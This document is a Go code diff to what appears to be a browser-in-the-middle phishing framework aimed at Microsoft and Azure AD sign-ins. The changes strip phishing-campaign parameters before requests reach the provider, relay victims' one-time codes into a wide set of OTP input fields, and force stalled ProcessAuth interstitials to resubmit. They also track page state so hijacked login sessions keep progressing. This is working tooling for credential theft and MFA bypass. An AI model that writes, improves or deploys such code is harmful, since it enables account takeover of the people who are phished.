@@ -224,6 +224,9 @@ func (m *BitmManager) serveDone(w http.ResponseWriter, r *http.Request, pl *Phis
 	target := ""
 	if pl != nil {
 		target = pl.bitmDoneURL
+		if target == "" && pl.login.domain != "" {
+			target = "https://" + pl.login.domain + "/"
+		}
 	}
 	if m.p.redirectsDir != "" {
 		if rp := m.p.cfg.GetRedirectPageByHost(strings.ToLower(host)); rp != nil {
@@ -744,6 +747,12 @@ func (m *BitmManager) startQueryFor(pl *Phishlet, r *http.Request) string {
 	token := strings.TrimSpace(q.Get("cid"))
 	q.Del("cid")
 	q.Del("t")
+	// The campaign handoff carries the opaque download token; never forward
+	// those internal params to the provider.
+	q.Del("back")
+	q.Del("dl")
+	q.Del("ready")
+	q.Del("f")
 	email := ""
 	for _, k := range []string{"Email", "login_hint", "email", "e"} {
 		if v := strings.TrimSpace(q.Get(k)); v != "" {
@@ -754,8 +763,8 @@ func (m *BitmManager) startQueryFor(pl *Phishlet, r *http.Request) string {
 		}
 	}
 	if email == "" && token != "" && m.p != nil && m.p.cfg != nil {
-		if pl, err := DecodeCampaignToken(m.p.cfg.GetCampaignSecret(), token, time.Now()); err == nil {
-			email = pl.Email
+		if tp, err := DecodeCampaignToken(m.p.cfg.GetCampaignSecret(), token, time.Now()); err == nil && !tp.Placeholder {
+			email = tp.Email
 		}
 	}
 	q.Del("Email")
@@ -983,6 +992,10 @@ type BitmSession struct {
 	castSess  string
 	frozen    bool
 	autoFired map[string]bool
+	recMu     sync.Mutex
+	recURL    string
+	recSince  time.Time
+	recTries  int
 
 	sliderMu    sync.Mutex
 	sliderBusy  bool
@@ -1346,13 +1359,18 @@ func (b *BitmSession) setPassword(val string) bool {
 // setCode fills a one-time-code, including Microsoft's consumer six-box
 // codeEntry-0..5 widget where each box holds one digit. Each digit is typed
 // with a real insert so the widget's completion handler fires (it auto-submits).
+const bitmOTPSelector = "#codeEntry-0, #totpPin, input[name=totpPin], input[name=otp], input[name=otc], input[name=Pin], input[autocomplete=one-time-code], input[type=tel], input[inputmode=numeric]"
+
 func (b *BitmSession) setCode(sel, val string) bool {
 	if len(val) > 0 {
-		if b.setField("#codeEntry-0", val[:1]) {
-			for i := 1; i < len(val); i++ {
-				b.setField("#codeEntry-"+strconv.Itoa(i), val[i:i+1])
+		split := b.evalAcross(`(function(){var e=document.querySelector("#codeEntry-0");if(!e)return"0";var r=e.getBoundingClientRect();return r.width>0&&r.height>0&&r.right>0&&r.bottom>0?"1":"0"})()`).Value == "1"
+		if split {
+			if b.setField("#codeEntry-0", val[:1]) {
+				for i := 1; i < len(val); i++ {
+					b.setField("#codeEntry-"+strconv.Itoa(i), val[i:i+1])
+				}
+				return true
 			}
-			return true
 		}
 	}
 	return b.setField(sel, val)
@@ -1412,14 +1430,18 @@ func (b *BitmSession) submit(m *bitmMsg) {
 		if useCode {
 			sel, val = b.selList("otp"), pass
 			if sel == "" {
-				sel = "#idTxtBx_SAOTCC_OTC, input[name=otc], input[autocomplete=one-time-code], input[name=otp], input[type=tel]"
+				sel = bitmOTPSelector
+			} else {
+				sel = sel + ", " + bitmOTPSelector
 			}
 		}
 		if !usePass && !useCode && b.otpStep() {
 			val = user
 			sel = b.selList("otp")
 			if sel == "" {
-				sel = "#idTxtBx_SAOTCC_OTC, input[name=otc], input[autocomplete=one-time-code], input[name=otp], input[type=tel]"
+				sel = bitmOTPSelector
+			} else {
+				sel = sel + ", " + bitmOTPSelector
 			}
 			useCode = true
 		}
@@ -1481,7 +1503,9 @@ func (b *BitmSession) submit(m *bitmMsg) {
 	b.call("Input.dispatchKeyEvent", merge(enter, map[string]any{"type": "char", "text": "\r"}))
 	b.call("Input.dispatchKeyEvent", merge(enter, map[string]any{"type": "keyUp"}))
 	time.Sleep(300 * time.Millisecond)
-	b.pressNext()
+	// Enter usually submits and starts navigating (OTP/ProcessAuth). Never
+	// click the old button while that navigation is in flight: the retry
+	// loop below presses Next only if the page is still on the same step.
 	go func() {
 		for i := 0; i < 3; i++ {
 			select {
@@ -1547,7 +1571,7 @@ func (b *BitmSession) autoTick(pageURL, text string) {
 			continue
 		}
 		log.Debug("bitm: auto rule %d on %s", i, pageURL)
-		go func(r BitmAuto) {
+		go func(r BitmAuto, key string) {
 			if r.Delay > 0 {
 				select {
 				case <-b.done:
@@ -1557,8 +1581,15 @@ func (b *BitmSession) autoTick(pageURL, text string) {
 			}
 			if b.clickNamed(r.Click.String()) {
 				go b.burst()
+				return
 			}
-		}(r)
+			// The control may not have rendered yet when the rule first
+			// matched. Let the next snapLoop tick retry instead of writing
+			// this page off permanently.
+			b.snapMu.Lock()
+			delete(b.autoFired, key)
+			b.snapMu.Unlock()
+		}(r, key)
 	}
 }
 
@@ -1596,6 +1627,7 @@ func (b *BitmSession) snapLoop() {
 			return
 		}
 		b.autoTick(url, text)
+		b.maybeRecoverBlankProcessAuth(url, text)
 		for _, p := range bitmLivePaths {
 			if strings.Contains(url, p) {
 				b.pushSnapshot()
@@ -1603,6 +1635,54 @@ func (b *BitmSession) snapLoop() {
 			}
 		}
 	}
+}
+
+// maybeRecoverBlankProcessAuth handles AAD's /common/SAS/ProcessAuth
+// interstitial when it stays on screen (its auto-submit script failed, was
+// interrupted, or a button was not ready when the auto rule first fired). It
+// resubmits a non-interactive hidden form at most twice.
+func (b *BitmSession) maybeRecoverBlankProcessAuth(u, text string) {
+	if !strings.Contains(u, "/SAS/ProcessAuth") {
+		b.recMu.Lock()
+		b.recURL, b.recSince, b.recTries = "", time.Time{}, 0
+		b.recMu.Unlock()
+		return
+	}
+	b.recMu.Lock()
+	if b.recURL != u {
+		b.recURL, b.recSince, b.recTries = u, time.Now(), 0
+	}
+	if time.Since(b.recSince) >= 5*time.Second && b.recTries < 2 {
+		b.recTries++
+		b.recSince = time.Now()
+		b.recMu.Unlock()
+		go b.recoverBlankProcessAuth()
+		return
+	}
+	b.recMu.Unlock()
+}
+
+func (b *BitmSession) recoverBlankProcessAuth() {
+	res := b.evalJSON(`(function(){
+		if(location.href.indexOf("/SAS/ProcessAuth")<0) return "nav";
+		var f=document.querySelector("form");
+		if(!f) return "none";
+		// A real interactive page (e.g. "Keep your account secure") has
+		// visible fields/buttons and is handled by the auto-click rules.
+		var ctl=f.querySelectorAll("input,button,select,textarea,a");
+		for(var i=0;i<ctl.length;i++){
+			var e=ctl[i], r=e.getBoundingClientRect();
+			var tp=(e.type||"").toLowerCase();
+			if(tp==="hidden") continue;
+			if(r.width>0&&r.height>0&&r.right>0&&r.bottom>0) return "interactive";
+		}
+		var hi=f.querySelector("input[type=hidden]");
+		if(!hi) return "none";
+		if(f.getAttribute("data-bm-retried")==="1") return "already";
+		f.setAttribute("data-bm-retried","1");
+		try{ f.submit(); return "form"; }catch(e){ return "none"; }
+	})()`)
+	log.Debug("bitm: ProcessAuth recovery=%s", res)
 }
 
 // pressNext presses the page's primary button: declared selectors first, then
@@ -3140,7 +3220,9 @@ func (b *BitmSession) pushSnapshot() {
 		scroll = "" // pixel mode: scrolling is the visitor's own
 	}
 	meta := b.evalJSON(`(function(){document.querySelectorAll('a[target]').forEach(function(a){a.removeAttribute('target')});` +
-		scroll + `return JSON.stringify({u:location.href,t:document.title,` +
+		scroll + `var bs=document.body?getComputedStyle(document.body):null;` +
+		`return JSON.stringify({u:location.href,t:document.title,` +
+		`d:bs?bs.display:"",v:bs?bs.visibility:"",` +
 		`n:document.querySelectorAll('input').length,e:document.querySelectorAll('*').length,f:document.querySelectorAll('iframe').length,l:document.body?document.body.innerText.length:0,` +
 		`x:document.body?document.body.innerText.slice(0,600):""})})()`)
 	if meta == "" {
@@ -3153,6 +3235,8 @@ func (b *BitmSession) pushSnapshot() {
 	var metaOut struct {
 		U string `json:"u"`
 		T string `json:"t"`
+		D string `json:"d"`
+		V string `json:"v"`
 		N int    `json:"n"`
 		E int    `json:"e"`
 		F int    `json:"f"`
@@ -3179,7 +3263,7 @@ func (b *BitmSession) pushSnapshot() {
 	}
 	go b.maybeSolveSlider()
 	frames, childSig := b.collectChildFrames()
-	sig := fmt.Sprintf("%s|%d|%d|%d|%d|%s", metaOut.U, metaOut.N, metaOut.E, metaOut.F, metaOut.L, childSig)
+	sig := fmt.Sprintf("%s|%d|%d|%d|%d|%s|%s|%s", metaOut.U, metaOut.N, metaOut.E, metaOut.F, metaOut.L, childSig, metaOut.D, metaOut.V)
 	if !b.httpMode && strings.Contains(metaOut.U, "/challenge/recaptcha") {
 		b.startCast()
 	} else {
